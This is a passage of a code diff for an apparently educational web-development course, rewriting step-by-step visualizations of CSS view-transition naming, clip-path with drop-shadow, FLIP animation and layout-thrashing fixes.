+                    "<b>Conclusion.</b> Scroll timelines tie motion to scrolling, and view transitions morph between two states, within a page or across pages."],
             ]);
         },
     };
 
     VIZ["q32-scroll-view-morph"] = {
         title: "View Transitions Uniqueness Invariant: Duplicate Name Abort vs Per-ID + Class",
-        legend: [["lg-out", "duplicate name: animation skipped"], ["lg-done", "unique name + shared class"]],
+        legend: [["lg-out", "duplicate name"], ["lg-done", "unique name"], ["lg-act", "current step"]],
         options: [
             { value: "unique", label: "Optimal: Unique album-art-1 + view-transition-class: album-art" },
             { value: "dup", label: "Baseline Bug: 12 Cards Share view-transition-name: album-art" },
         ],
         build(opt = "unique") {
             if (opt === "dup") {
-                return trace([
-                    {
-                        stage: cellsHTML(["Card 1: album-art", "Card 2: album-art", "Card 3: album-art"], { 0: "is-out", 1: "is-out", 2: "is-out" }, { 0: "COLLISION!", 1: "COLLISION!" }),
-                        note: "Static CSS <code>.album-thumb { view-transition-name: album-art }</code> assigns the exact same name to all 12 visible cards!",
-                    },
-                    {
-                        stage: rowHTML("Snapshot Capture", [{ t: "Engine cannot tell WHICH of 12 'album-art' boxes morphs into detail hero!", c: "is-out" }]),
-                        note: "During old-state capture, multiple visible nodes claim <code>album-art</code> simultaneously.",
-                    },
-                    {
-                        stage: rowHTML("Runtime Result", [{ t: "Unexpected duplicate view-transition-name -> ANIMATION IS SKIPPED (page still changes)", c: "is-out" }]),
-                        note: "Browser cancels the entire View Transition and jumps instantaneously with zero animation.",
-                    },
-                    {
-                        stage: rowHTML("rule", [{ t: "Every simultaneously visible named element MUST have a unique view-transition-name!", c: "is-done" }]),
-                        note: "<b>Conclusion.</b> Never apply a static shared <code>view-transition-name</code> class across multiple visible list items.",
-                    },
+                const cards = (cls, tags = {}) => cellsHTML(["album-art", "album-art", "album-art", "..."], { 0: cls, 1: cls, 2: cls }, tags);
+                return duo([
+                    [codeHTML([".album-thumb { view-transition-name: album-art; }", ".album-hero  { view-transition-name: album-art; }"], { 0: "is-act" }),
+                        "The goal: a clicked thumbnail morphs into the hero on <code>/albums/42</code> by sharing the name <code>album-art</code>."],
+                    [cards("is-act"),
+                        "The static class rule matches all <code>12</code> visible cards, not only the clicked one."],
+                    [card("User clicks card 42", [["a view transition starts", "is-act"], ["capture every named element", "is-act"]]),
+                        "The transition begins by capturing the old state of each named element."],
+                    [cards("is-out", { 0: "same!", 1: "same!", 2: "same!" }),
+                        "Twelve visible elements claim <code>album-art</code>. A name must identify exactly one."],
+                    [card("Browser result", [["InvalidStateError: duplicate name", "is-out"], ["the whole animation is skipped", "is-out"], ["the DOM update or navigation still happens", "is-done"]]),
+                        "The page changes instantly. Nothing is broken except that there is no animation at all."],
+                    [card("Which box would morph?", [["card 1 to hero?", "is-cmp"], ["card 42 to hero?", "is-cmp"], ["no way to choose", "is-out"]]),
+                        "The browser cannot pick one of the twelve as the partner of the hero."],
+                    [cellsHTML(["album-art-41", "album-art-42", "album-art-43", "..."], { 0: "is-done", 1: "is-done", 2: "is-done" }),
+                        "The fix is one name per album. The hero on <code>/albums/42</code> uses <code>album-art-42</code>."],
+                    [codeHTML(['<img style="view-transition-name: album-art-42">'], { 0: "is-done" }),
+                        "<b>Conclusion.</b> A <code>view-transition-name</code> must be unique among the elements visible at that moment."],
                 ]);
             }
-            return trace([
-                {
-                    stage: cellsHTML(["Card 1: album-art-1", "Card 2: album-art-2", "Card 3: album-art-3"], { 0: "is-done", 1: "is-done", 2: "is-done" }, { 0: "unique!", 1: "unique!", 2: "unique!" }),
-                    note: "Step 1: Bind deterministic per-entity names (<code>style=\"view-transition-name: album-art-1\"</code>).",
-                },
-                {
-                    stage: rowHTML("2. Shared Animation Class", [{ t: ".album-thumb { view-transition-class: album-art }", c: "is-act" }]),
-                    note: "Step 2: Group all items under one shared <code>view-transition-class: album-art</code>.",
-                },
-                {
-                    stage: rowHTML("3. Single CSS Timing Rule", [{ t: "::view-transition-group(*.album-art) { animation-duration: 280ms }", c: "is-done" }]),
-                    note: "Step 3: Style all N transitions in one CSS selector instead of generating N dynamic <code>@keyframes</code> rules!",
-                },
-                {
-                    stage: rowHTML("4. MPA Navigation", [{ t: "@view-transition { navigation: auto } morphs /albums -> /albums/1 in 0 JS!", c: "is-done" }]),
-                    note: "<b>Conclusion.</b> Unique per-item <code>view-transition-name</code> paired with shared <code>view-transition-class</code> scales cleanly across MPA and SPA grids.",
-                },
+            const cards = (cls, mid = cls) => cellsHTML(["album-art-41", "album-art-42", "album-art-43", "..."], { 0: cls, 1: mid, 2: cls });
+            return duo([
+                [codeHTML(['<img class="album-thumb" style="view-transition-name: album-art-41">', '<img class="album-thumb" style="view-transition-name: album-art-42">'], { 1: "is-act" }),
+                    "Each thumbnail gets a name built from its album id."],
+                [cards("is-done"),
+                    "All visible names are different, so capture can succeed."],
+                [codeHTML([".album-thumb { view-transition-class: album-art; }"], { 0: "is-act" }),
+                    "The names differ, but a shared <code>view-transition-class</code> groups them for styling."],
+                [codeHTML(["::view-transition-group(*.album-art) {", "    animation-duration: 280ms;", "}"], { 0: "is-act" }),
+                    "One selector sets the timing for every album. You do not need a rule per id."],
+                [codeHTML(["@view-transition { navigation: auto; }"], { 0: "is-act" }),
+                    "Both <code>/albums</code> and <code>/albums/42</code> opt in, so a normal link navigation between them is animated."],
+                [cards("is-idle", "is-act"),
+                    "The user clicks album <code>42</code>. Its old position and size are captured under <code>album-art-42</code>."],
+                [draw(190, [[60, 60, 110, 70, "thumbnail 42", "n-act"], [420, 30, 260, 140, "hero: album-art-42", "n-done"]], [[380, 18, "same name on both pages"]], arrowHTML(182, 96, 408, 96, "e-act")),
+                    "The hero on the next page has the same name, so the two are paired and the thumbnail morphs into it."],
+                [card("Result", [["one match per name", "is-done"], ["one CSS rule for all 12 albums", "is-done"], ["no JavaScript needed for the page-to-page case", "is-done"]]),
+                    "<b>Conclusion.</b> Give each item a unique <code>view-transition-name</code> and style them together with <code>view-transition-class</code>."],
             ]);
         },
     };
 
     VIZ["t33-clip-mask-filters"] = {
         title: "Alpha Contour drop-shadow(), Feathered mask-image & Equal-Vertex clip-path",
-        legend: [["lg-done", "clean GPU shader output"], ["lg-out", "clipped shadow / vertex snap"]],
+        legend: [["lg-done", "clean result"], ["lg-out", "clipped or wrong"], ["lg-act", "current technique"]],
         build() {
-            return trace([
-                {
-                    stage: rowHTML("1. Contour Shadow", [{ t: "Parent filter: drop-shadow(...) -> wraps child clip-path polygon silhouette!", c: "is-done" }]),
-                    note: "Rule 1: Apply <code>filter: drop-shadow()</code> on the <b>parent wrapper</b> so the child's <code>clip-path</code> doesn't slice off its own shadow!",
-                },
-                {
-                    stage: rowHTML("2. Equal-Vertex Morph", [{ t: "4-pt triangle (50% 0, 50% 0, 100% 100%, 0 100%) -> 4-pt rect (0 0, 100% 0, ...)", c: "is-done" }]),
-                    note: "Rule 2: Matching vertex counts (<code>4 → 4</code>) lets CSS smoothly interpolate polygon coordinates instead of snapping discretely.",
-                },
-                {
-                    stage: rowHTML("3. Alpha mask-image", [{ t: "mask-image: linear-gradient(to right, #000 calc(100% - 36px), transparent)", c: "is-done" }]),
-                    note: "Rule 3: <code>mask-image</code> multiplies true alpha to <code>0</code>, dissolving overflow edges cleanly over any light, dark, or gradient background.",
-                },
-                {
-                    stage: rowHTML("4. Aspect Media Crop", [{ t: "aspect-ratio: 1 / 1; object-fit: cover -> scales 1600x900 to 533x300 & crops +-116.5px", c: "is-done" }]),
-                    note: "<b>Conclusion.</b> Parent <code>drop-shadow</code>, equal-vertex <code>clip-path</code>, alpha <code>mask-image</code>, and <code>object-fit: cover</code> solve complex visual framing cleanly.",
-                },
+            return duo([
+                [card("box-shadow on a transparent shape", [["traces the border box", "is-out"], ["ignores the logo's or triangle's outline", "is-out"]]),
+                    "<code>box-shadow</code> always follows the rectangular border box (and its <code>border-radius</code>), even behind a transparent PNG."],
+                [card("filter: drop-shadow(0 8px 16px ...)", [["reads the alpha of what was painted", "is-act"], ["shadow hugs the real outline", "is-done"]]),
+                    "<code>drop-shadow()</code> follows the visible pixels, so cut-outs and speech-bubble arrows get a correct shadow."],
+                [codeHTML([".bubble-wrap { filter: drop-shadow(0 8px 16px rgb(0 0 0 / 0.4)); }", ".bubble      { clip-path: polygon(/* ... */); }"], { 0: "is-act" }),
+                    "With <code>clip-path</code>, put the filter on a parent. On the same element the clip would cut the shadow off."],
+                [card("backdrop-filter: blur(12px)", [["blurs what is painted behind", "is-act"], ["needs a see-through background", "is-act"], ["many stacked layers cost GPU time", "is-cmp"]]),
+                    "<code>backdrop-filter</code> changes what is <b>behind</b> the element, which gives frosted glass."],
+                [codeHTML([".a { clip-path: polygon(50% 0, 50% 0, 100% 100%, 0 100%); }", ".a:hover { clip-path: polygon(0 0, 100% 0, 100% 100%, 0 100%); }"], { 0: "is-act", 1: "is-done" }),
+                    "Polygons animate smoothly only with the same number of points. The triangle repeats one point to have <code>4</code>, like the rectangle."],
+                [card("Outside the polygon", [["not painted", "is-out"], ["does not receive clicks or hover", "is-out"]]),
+                    "<code>clip-path</code> is a hard cut: the removed area is also gone for the pointer."],
+                [codeHTML(["mask-image: linear-gradient(", "    to right, #000 calc(100% - 36px), transparent);"], { 1: "is-act" }),
+                    "<code>mask-image</code> is soft: the last <code>36px</code> fade to transparent over any background, with no coloured overlay."],
+                [draw(150, [[90, 36, 320, 80, "", "n-act"], [163, 42, 174, 68, "300x300 box", "n-done"]], [[380, 20, "aspect-ratio: 1 / 1; object-fit: cover"], [250, 136, "image scaled from 1600x900 to 533x300"], [430, 80, "crops 116.7px on each side", "start"]]),
+                    "<code>object-fit: cover</code> scales a <code>1600x900</code> image to <code>533x300</code> to fill a <code>300x300</code> box, then crops the sides without stretching."],
+                [card("Pick the tool", [["shadow around a shape: drop-shadow on a parent", "is-done"], ["hard edge: clip-path", "is-done"], ["soft edge: mask-image", "is-done"], ["uniform tiles: aspect-ratio + object-fit", "is-done"]]),
+                    "<b>Conclusion.</b> Choose by the effect you need: <code>drop-shadow</code> for outlines, <code>clip-path</code> for cuts, <code>mask-image</code> for fades and <code>object-fit</code> for crops."],
             ]);
         },
     };
 
     VIZ["q33-clip-drop-shadow"] = {
         title: "Beveled Card Shadow: Self-Clipped box-shadow vs Parent filter: drop-shadow()",
-        legend: [["lg-out", "shadow sliced to 0px!"], ["lg-done", "true 45-deg beveled shadow"]],
+        legend: [["lg-out", "shadow cut away"], ["lg-done", "shadow follows the bevel"], ["lg-act", "current step"]],
         options: [
             { value: "parent-filter", label: "Optimal: Parent filter: drop-shadow() + Child clip-path" },
             { value: "same-node", label: "Baseline Bug: clip-path + box-shadow on Same Element" },
         ],
         build(opt = "parent-filter") {
+            /* Card outline as an SVG path: a rectangle, or with the 16px top-right bevel */
+            const pic = (bevel, shadow, cap) => {
+                const shape = (dx, dy, cls) =>
+                    bevel
+                        ? `<path d="M${240 + dx} ${40 + dy} H${484 + dx} L${520 + dx} ${76 + dy} V${130 + dy} H${240 + dx} Z" class="${cls}" stroke-width="2"/>`
+                        : `<rect x="${240 + dx}" y="${40 + dy}" width="280" height="90" class="${cls}" stroke-width="2"/>`;
+                return svgHTML(760, 170, (shadow ? shape(12, 14, "n-cmp") : "") + shape(0, 0, "n-idle") + capHTML(380, 22, cap) + capHTML(380, 90, "Active Telemetry Node"));
+            };
             if (opt === "same-node") {
-                return trace([
-                    {
-                        stage: rowHTML("1. Paint Stage", [{ t: ".bevel-card paints background + outer box-shadow (0 12px 24px)", c: "is-act" }]),
-                        note: "Step 1: Browser prepares the element's rectangular <code>box-shadow</code> outside its border box.",
-                    },
-                    {
-                        stage: rowHTML("2. Clip Stage", [{ t: "clip-path: polygon(...) discards ALL pixels outside the polygon!", c: "is-out" }]),
-                        note: "Step 2: <code>clip-path</code> applies to the entire element output — slicing away 100% of the outer shadow!",
-                    },
-                    {
-                        stage: rowHTML("Rendered Output", [{ t: "Beveled card renders completely flat with 0px of visible shadow!", c: "is-out" }]),
-                        note: "Even switching <code>box-shadow</code> to <code>filter: drop-shadow()</code> on the SAME clipped node still gets clipped!",
-                    },
-                    {
-                        stage: rowHTML("fix", [{ t: "Move filter: drop-shadow() one level up onto .bevel-shadow-wrap", c: "is-done" }]),
-                        note: "<b>Conclusion.</b> An element with <code>clip-path</code> cannot paint pixels outside its own clip boundary.",
-                    },
+                const code = (marks) => codeHTML([".bevel-card-bug {", "    clip-path: polygon(0 0, calc(100% - 16px) 0,", "        100% 16px, 100% 100%, 0 100%);", "    box-shadow: 0 12px 24px rgb(0 0 0 / 0.6);", "}"], marks);
+                return duo([
+                    [code({}),
+                        "One element gets both the bevel and the shadow."],
+                    [pic(false, false, "background painted"),
+                        "The browser first paints the card as a rectangle."],
+                    [pic(false, true, "box-shadow painted outside the border box"),
+                        "<code>box-shadow</code> is painted outside that rectangle, offset <code>12px</code> down with a blur."],
+                    [code({ 1: "is-act", 2: "is-act" }),
+                        "Then <code>clip-path</code> is applied to everything the element painted, including its shadow."],
+                    [pic(true, false, "after clipping: no shadow left"),
+                        "The polygon stays inside the card, so every shadow pixel outside is cut away."],
+                    [codeHTML([".bevel-card-bug {", "    clip-path: polygon(/* same */);", "    filter: drop-shadow(0 12px 24px rgb(0 0 0 / 0.6));", "}"], { 2: "is-out" }),
+                        "Switching to <code>drop-shadow()</code> on the same element does not help: the filter runs before the clip."],
+                    [card("Order on one element", [["1. filter", "is-act"], ["2. clip-path", "is-out"], ["3. mask and opacity", ""]]),
+                        "The order is fixed: <code>filter</code>, then clip, then mask and opacity. The clip always removes what the filter added outside."],
+                    [codeHTML(['<div class="bevel-shadow-wrap">', '    <div class="bevel-card">...</div>', "</div>"], { 0: "is-done" }),
+                        "<b>Conclusion.</b> An element's own <code>clip-path</code> cuts off its shadow. Put the shadow on a parent wrapper."],
                 ]);
             }
-            return trace([
-                {
-                    stage: rowHTML("1. Child Clips Shape", [{ t: ".bevel-card { clip-path: polygon(0 0, calc(100% - 16px) 0, 100% 16px, ...) }", c: "is-act" }]),
-                    note: "Step 1: Inner <code>.bevel-card</code> cuts the clean 45-degree chamfered corner silhouette.",
-                },
-                {
-                    stage: rowHTML("2. Parent Reads Alpha", [{ t: ".bevel-shadow-wrap { filter: drop-shadow(0 10px 20px rgb(0 0 0 / 0.55)) }", c: "is-act" }]),
-                    note: "Step 2: Unclipped parent wrapper samples the composited alpha mask of its clipped child.",
-                },
-                {
-                    stage: rowHTML("3. GPU Shader Output", [{ t: "Shadow follows the exact 45-degree diagonal bevel!", c: "is-done" }]),
-                    note: "Step 3: Unlike rectangular <code>box-shadow</code>, <code>drop-shadow()</code> hugs the diagonal cut seamlessly.",
-                },
-                {
-                    stage: rowHTML("Verified", [{ t: "Crisp chamfered surface + true contour elevation shadow", c: "is-done" }]),
-                    note: "<b>Conclusion.</b> Always separate <code>filter: drop-shadow()</code> (parent) from <code>clip-path</code> (child).",
-                },
+            return duo([
+                [codeHTML(['<div class="bevel-shadow-wrap">', '    <div class="bevel-card">Active Telemetry Node</div>', "</div>"], { 0: "is-act", 1: "is-act" }),
+                    "Two elements share the work: the child has the shape, the parent has the shadow."],
+                [pic(false, false, "child background: a rectangle"),
+                    "The child paints its background as a normal rectangle."],
+                [pic(true, false, "child clip-path cuts the corner"),
+                    "<code>clip-path</code> removes the top-right triangle, leaving a <code>16px</code> bevel."],
+                [codeHTML([".bevel-shadow-wrap {", "    filter: drop-shadow(0 10px 20px rgb(0 0 0 / 0.55));", "}"], { 1: "is-act" }),
+                    "The parent has no clip. Its filter works on the finished picture of its child."],
+                [card("What drop-shadow reads", [["opaque pixels: inside the polygon", "is-done"], ["transparent pixels: the cut corner", "is-cmp"]]),
+                    "<code>drop-shadow()</code> builds the shadow from the alpha shape, so the cut corner casts nothing."],
+                [pic(true, true, "shadow follows the diagonal edge"),
+                    "The shadow is shifted <code>10px</code> down, blurred, and follows the bevel. The unclipped parent lets it show."],
+                [card("Compare", [["box-shadow: follows the border box", "is-out"], ["drop-shadow on a parent: follows the visible shape", "is-done"]]),
+                    "A <code>box-shadow</code> would still be rectangular. Only the alpha-based shadow matches the shape."],
+                [pic(true, true, "bevel and shadow together"),
+                    "<b>Conclusion.</b> Keep <code>clip-path</code> on the child and <code>filter: drop-shadow()</code> on the parent."],
             ]);
         },
     };
 
     VIZ["t34-flip-and-thrashing"] = {
-        title: "FLIP (First, Last, Invert, Play) 120fps Layout Transition & Thrash Avoidance",
-        legend: [["lg-act", "2 upfront DOM reads"], ["lg-done", "120fps GPU compositor glide"]],
+        title: "Layout Thrash Avoidance & FLIP (First, Last, Invert, Play)",
+        legend: [["lg-act", "current step"], ["lg-done", "cheap: batched read / compositor"], ["lg-out", "forced synchronous layout"]],
         build() {
+            const loop = ["const w = box.offsetWidth;          // read", "card.style.width = w * 0.5 + 'px';  // write", "// next card: read again ..."];
+            const board = (title, boxes) => layoutStageSVG(760, 134, title, boxes);
+            const at = (x, label, state) => ({ x, y: 38, w: 170, h: 64, label, state });
             return trace([
                 {
-                    stage: layoutStageSVG(760, 134, "1. FIRST: Read first = card.getBoundingClientRect() -> (x: 20, y: 40)", [
-                        { x: 40, y: 38, w: 150, h: 64, label: "First @ (20, 40)", state: "n-act" },
-                    ]),
-                    note: "<b>F (First):</b> Measure starting coordinates <code>(20, 40)</code> once while layout is clean.",
+                    stage: rowHTML("normal frame", [{ t: "JS writes styles", c: "is-act" }, { t: "1 Layout" }, { t: "Paint" }]),
+                    note: "The browser normally collects all style writes and runs <b>one</b> Layout at the end of the frame, right before Paint.",
                 },
                 {
-                    stage: layoutStageSVG(760, 134, "2. LAST: Append Card to Column 3 & Read last -> (x: 220, y: 40)", [
-                        { x: 40, y: 38, w: 150, h: 64, label: "(old spot)", state: "n-idle" },
-                        { x: 440, y: 38, w: 150, h: 64, label: "Last @ (220, 40)", state: "n-act" },
-                    ]),
-                    note: "<b>L (Last):</b> Mutate DOM to its final state immediately and read <code>last = (220, 40)</code> (<code>dx = 20 - 220 = -200px</code>).",
+                    stage: stackHTML(codeHTML(loop, { 0: "is-done", 1: "is-act" }), rowHTML("layout", [{ t: "dirty", c: "is-cmp" }])),
+                    note: "The first read is cheap because layout is clean. Then <code>card.style.width</code> is written, so layout is now <b>dirty</b>.",
                 },
                 {
-                    stage: layoutStageSVG(760, 134, "3. INVERT: Apply Instant transform: translate(-200px, 0) Before Paint!", [
-                        { x: 40, y: 38, w: 150, h: 64, label: "Visually Back @ First!", state: "n-act" },
-                        { x: 440, y: 38, w: 150, h: 64, label: "(Real DOM Box Already Here)", state: "n-idle" },
-                    ]),
-                    note: "<b>I (Invert):</b> Apply <code>translate(-200px, 0)</code> before the frame paints so the card visually starts at Column 1!",
+                    stage: stackHTML(codeHTML(loop, { 0: "is-out", 2: "is-act" }), factRow("layout", [{ t: "forced to run now, inside JS", c: "is-bad" }])),
+                    note: "The next <code>offsetWidth</code> must be exact, so the browser runs Style and Layout <b>synchronously</b>, in the middle of your loop.",
                 },
                 {
-                    stage: layoutStageSVG(760, 134, "4. PLAY: Animate transform -> translate(0, 0) Over 260ms on GPU (0 Reflows!)", [
-                        { x: 240, y: 38, w: 150, h: 64, label: "Gliding @ 120fps...", state: "n-done" },
-                        { x: 440, y: 38, w: 150, h: 64, label: "Target (0, 0)", state: "n-done" },
-                    ]),
-                    note: "<b>Conclusion.</b> FLIP pays 2 layout reads upfront at <code>t = 0ms</code> and runs the entire <code>260ms</code> motion on the GPU compositor with zero reflows.",
+                    stage: factRow("200 cards", [{ t: "200 forced layouts", c: "is-bad" }, { t: "~190ms frozen", c: "is-bad" }]),
+                    note: "Read, write, read, write over <code>200</code> cards forces about one layout per card. This is <b>layout thrashing</b>.",
+                },
+                {
+                    stage: stackHTML(codeHTML(["const target = box.offsetWidth * 0.5 + 'px'; // read once", "for (const card of cards)", "  card.style.width = target;                 // writes only"], { 0: "is-done", 2: "is-done" }), factRow("200 cards", [{ t: "1 layout at frame end", c: "is-done" }, { t: "~1.4ms", c: "is-done" }])),
+                    note: "The fix is to batch: <b>read first</b>, then write. Nothing reads after a write, so only one deferred layout runs.",
+                },
+                {
+                    stage: board("FLIP 1. FIRST: card.getBoundingClientRect() -> (x: 20, y: 40)", [at(40, "card @ (20, 40)", "n-act")]),
+                    note: "Now animate a move with <b>FLIP</b>. <b>First:</b> measure the start box <code>(20, 40)</code> while layout is clean.",
+                },
+                {
+                    stage: board("FLIP 2. LAST: move the card in the DOM, measure -> (x: 220, y: 40)", [at(40, "(old spot)", "n-idle"), at(440, "card @ (220, 40)", "n-act")]),
+                    note: "<b>Last:</b> change the DOM to the final state and measure again: <code>(220, 40)</code>. The difference is <code>dx = 20 - 220 = -200px</code>.",
+                },
+                {
+                    stage: board("FLIP 3. INVERT: translate(-200px, 0) before the next paint", [at(40, "looks like start", "n-act"), at(440, "real layout box", "n-idle")]),
+                    note: "<b>Invert:</b> apply <code>translate(-200px, 0)</code> with no transition. The user still sees the card at the start, although layout is already final.",
+                },
+                {
+                    stage: board("FLIP 4. PLAY: animate translate back to 0 on the compositor", [at(240, "gliding...", "n-done"), at(440, "target (0, 0)", "n-done")]),
+                    note: "<b>Play:</b> animate the transform from <code>-200px</code> to <code>0</code>. Transform changes need no Layout, so there are no reflows during the motion.",
+                },
+                {
+                    stage: stackHTML(factRow("thrash fix", [{ t: "read all, then write all", c: "is-done" }]), factRow("move fix", [{ t: "2 measurements at t = 0", c: "is-done" }, { t: "0 layouts while moving", c: "is-done" }])),
+                    note: "<b>Conclusion.</b> Do not mix layout reads and writes in a loop. To move an element, use FLIP: measure twice, then animate only <code>transform</code>.",
                 },
             ]);
         },
@@ -3656,179 +3638,323 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
 
     VIZ["q34-layout-thrash-flip"] = {
         title: "DOM Loop Performance: Interleaved Read/Write Thrashing vs Batched Passes",
-        legend: [["lg-out", "forced synchronous reflow!"], ["lg-done", "0 forced reflows"]],
+        legend: [["lg-out", "forced synchronous reflow!"], ["lg-done", "0 forced reflows"], ["lg-act", "current step"]],
         options: [
             { value: "batched", label: "Optimal: Read-All Pass -> Write-All Pass (0 Thrash)" },
             { value: "thrash", label: "Baseline: Interleaved offsetHeight + style.minHeight Loop" },
         ],
         build(opt = "batched") {
+            const rows = ["r0", "r1", "r2", "...", "r149"];
+            const dom = (marks, tags, layout, bad) =>
+                stackHTML(rowHTML("row pairs", []), cellsHTML(rows, marks, tags), factRow("layout", [{ t: layout, c: bad ? "is-bad" : "is-done" }]));
             if (opt === "thrash") {
+                const loop = ["for (const row of rows) {", "  const h = row.firstElementChild.offsetHeight; // read", "  row.lastElementChild.style.minHeight = h + 'px'; // write", "}"];
                 return trace([
                     {
-                        stage: cellsHTML(["Iter 1: Read -> Write", "Iter 2: FORCED REFLOW!", "Iter 3: FORCED REFLOW!", "Iter 150: FORCED REFLOW!"], { 1: "is-out", 2: "is-out", 3: "is-out" }),
-                        note: "Iter 1 writes <code>style.minHeight</code>, marking Layout dirty before Iter 2 starts.",
+                        stage: stackHTML(codeHTML(loop), dom({}, {}, "clean", false)),
+                        note: "A click handler equalizes <code>150</code> row pairs. It reads one height and writes one style in the same loop.",
                     },
                     {
-                        stage: rowHTML("Iter 2..150", [{ t: "Reading el.offsetHeight while dirty forces immediate synchronous C++ Layout!", c: "is-out" }]),
-                        note: "JavaScript freezes 149 times inside the loop while the engine re-solves document geometry synchronously!",
+                        stage: stackHTML(codeHTML(loop, { 1: "is-act" }), dom({ 0: "is-active" }, { 0: "read" }, "clean", false)),
+                        note: "Row 0: the read of <code>offsetHeight</code> is cheap because nothing has changed yet.",
                     },
                     {
-                        stage: rowHTML("DevTools Flamechart", [{ t: "149 purple 'Forced reflow' triangles = 180ms main-thread block (poor INP!)", c: "is-out" }]),
-                        note: "A single click handler blows nearly the entire <code>200ms</code> Core Web Vitals INP budget.",
+                        stage: stackHTML(codeHTML(loop, { 2: "is-act" }), dom({ 0: "is-active" }, { 0: "write" }, "dirty", true)),
+                        note: "Row 0: writing <code>style.minHeight</code> makes the layout <b>dirty</b>.",
                     },
                     {
-                        stage: rowHTML("fix", [{ t: "Batch ALL reads into an array first, then perform ALL writes (or use CSS Grid!)", c: "is-done" }]),
-                        note: "<b>Conclusion.</b> Never interleave geometric DOM reads (<code>offsetHeight</code>, <code>getBoundingClientRect</code>) and style writes inside a loop.",
+                        stage: stackHTML(codeHTML(loop, { 1: "is-out" }), dom({ 0: "is-done", 1: "is-out" }, { 1: "reflow!" }, "recomputed now", true)),
+                        note: "Row 1: the read needs a correct height, so the browser must run layout <b>right now</b>. This is the first forced reflow.",
+                    },
+                    {
+                        stage: stackHTML(codeHTML(loop, { 2: "is-act" }), dom({ 0: "is-done", 1: "is-active" }, { 1: "write" }, "dirty again", true)),
+                        note: "Row 1 writes its style and the layout is dirty again. The work just done is thrown away.",
+                    },
+                    {
+                        stage: stackHTML(codeHTML(loop, { 1: "is-out" }), dom({ 0: "is-done", 1: "is-done", 2: "is-out" }, { 2: "reflow!" }, "recomputed again", true)),
+                        note: "Row 2 forces another reflow. Every following row repeats the same pair: <b>write dirties, read forces</b>.",
+                    },
+                    {
+                        stage: dom({ 0: "is-done", 1: "is-out", 2: "is-out", 3: "is-out", 4: "is-out" }, { 4: "reflow!" }, "149 forced reflows", true),
+                        note: "By row 149 the loop has forced <code>149</code> synchronous reflows (all rows except the first).",
+                    },
+                    {
+                        stage: factRow("DevTools", [{ t: "149 'Forced reflow' warnings", c: "is-bad" }, { t: "180ms long task", c: "is-bad" }]),
+                        note: "The main thread is blocked for <code>180ms</code>. That is almost the whole <code>200ms</code> budget for a good INP.",
+                    },
+                    {
+                        stage: factRow("fix", [{ t: "read all first", c: "is-done" }, { t: "then write all", c: "is-done" }, { t: "or CSS Grid", c: "is-done" }]),
+                        note: "<b>Conclusion.</b> Never mix geometry reads such as <code>offsetHeight</code> with style writes in one loop: each write makes the next read expensive.",
                     },
                 ]);
             }
+            const read = "const heights = rows.map(r => r.firstElementChild.offsetHeight);";
+            const write = "rows.forEach((r, i) => r.lastElementChild.style.minHeight = heights[i] + 'px');";
             return trace([
                 {
-                    stage: rowHTML("Phase 1: Read All (150x)", [{ t: "const heights = rows.map(r => r.firstElementChild.offsetHeight) -> 0 reflows!", c: "is-done" }]),
-                    note: "Phase 1: Because zero styles were mutated during the read loop, layout stays clean and all 150 reads return from cached geometry!",
+                    stage: stackHTML(codeHTML([read, write]), dom({}, {}, "clean", false)),
+                    note: "Same job, same <code>150</code> row pairs, but split into two passes: one that only reads, one that only writes.",
                 },
                 {
-                    stage: rowHTML("Phase 2: Write All (150x)", [{ t: "rows.forEach((r, i) => r.lastElementChild.style.minHeight = heights[i] + 'px')", c: "is-act" }]),
-                    note: "Phase 2: Pure writes dirty layout without reading it back synchronously.",
+                    stage: stackHTML(codeHTML([read, write], { 0: "is-act" }), dom({ 0: "is-active" }, { 0: "read" }, "clean", false)),
+                    note: "Pass 1, row 0: read the height and keep it in the <code>heights</code> array. No style is touched.",
                 },
                 {
-                    stage: rowHTML("End of Frame", [{ t: "Browser runs 1 single deferred Layout pass before Paint (~1.4ms total!)", c: "is-done" }]),
-                    note: "Total main-thread time drops from <code>180ms</code> down to <code>~1.4ms</code> (<code>128×</code> faster!).",
+                    stage: stackHTML(codeHTML([read, write], { 0: "is-act" }), dom({ 0: "is-done", 1: "is-active" }, { 1: "read" }, "clean", false)),
+                    note: "Pass 1, row 1: layout is <b>still clean</b>, so this read is answered from the existing geometry.",
                 },
                 {
-                    stage: rowHTML("Zero-JS CSS Upgrade", [{ t: ".row-pair { display: grid; grid-template-columns: 1fr 1fr } -> 0 lines of JS!", c: "is-done" }]),
-                    note: "<b>Conclusion.</b> Let CSS Grid equalize sibling heights natively, and strictly separate Read-All → Write-All whenever JS must measure DOM boxes.",
+                    stage: stackHTML(codeHTML([read, write], { 0: "is-done" }), dom({ 0: "is-done", 1: "is-done", 2: "is-done", 3: "is-done", 4: "is-done" }, {}, "clean, 0 forced reflows", false)),
+                    note: "Pass 1 ends: <code>150</code> heights collected and <code>0</code> forced reflows.",
+                },
+                {
+                    stage: stackHTML(codeHTML([read, write], { 0: "is-done", 1: "is-act" }), dom({ 0: "is-active" }, { 0: "write" }, "dirty (nobody reads it)", false)),
+                    note: "Pass 2, row 0: write <code>minHeight</code>. Layout is dirty, but that costs nothing until somebody asks for geometry.",
+                },
+                {
+                    stage: stackHTML(codeHTML([read, write], { 0: "is-done", 1: "is-act" }), dom({ 0: "is-done", 1: "is-done", 2: "is-done", 3: "is-done", 4: "is-active" }, { 4: "write" }, "still just dirty", false)),
+                    note: "Pass 2 writes all the other rows. The browser simply collects the changes.",
+                },
+                {
+                    stage: factRow("end of frame", [{ t: "1 deferred Layout", c: "is-done" }, { t: "then Paint", c: "is-done" }, { t: "~1.4ms total", c: "is-done" }]),
+                    note: "One normal layout runs before Paint. The work drops from <code>180ms</code> to about <code>1.4ms</code>.",
+                },
+                {
+                    stage: codeHTML([".row-pair {", "  display: grid;", "  grid-template-columns: repeat(2, minmax(0, 1fr));", "  align-items: stretch;", "}"], { 1: "is-done", 3: "is-done" }),
+                    note: "Better still: put each pair in one Grid row. Cells stretch to the same height and the JavaScript can be deleted.",
+                },
+                {
+                    stage: factRow("rule", [{ t: "CSS first", c: "is-done" }, { t: "if JS must measure: read all, then write all", c: "is-done" }]),
+                    note: "<b>Conclusion.</b> Let CSS Grid equalize sibling heights. When JavaScript must measure, keep the read pass and the write pass strictly apart.",
                 },
             ]);
         },
     };
 
     VIZ["t35-containment-cwv"] = {
-        title: "content-visibility: auto & Core Web Vitals (LCP, CLS, INP) Optimization",
-        legend: [["lg-done", "eagerly rendered / 0 CLS"], ["lg-cmp", "deferred via content-visibility: auto"]],
